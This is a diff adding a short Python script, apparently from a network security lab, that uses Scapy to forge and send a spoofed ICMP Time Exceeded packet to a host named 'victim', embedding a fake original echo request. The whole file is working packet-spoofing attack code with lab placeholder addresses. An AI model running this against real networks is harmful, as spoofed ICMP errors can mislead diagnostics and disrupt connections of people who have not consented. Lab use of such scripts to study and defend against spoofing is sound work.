@@ -1,0 +1,17 @@
+from scapy.all import *
+
+# Host who will receive the ICMP Time Exceeded message
+victim = "<lab:ip_3274>"
+
+# The original packet that "timed out" (embedded inside ICMP error)
+original_ip = IP(src=victim, dst="<lab:ip_0385>", ttl=1)
+original_payload = ICMP(type=8)  # Echo Request
+
+# ICMP Time Exceeded packet
+time_exceed_pkt = IP(src="<lab:ip_3273>", dst=victim) / \
+                  ICMP(type=11, code=0) / \
+                  original_ip / original_payload
+
+send(time_exceed_pkt)
+print("ICMP Time Exceeded packet sent.")
+
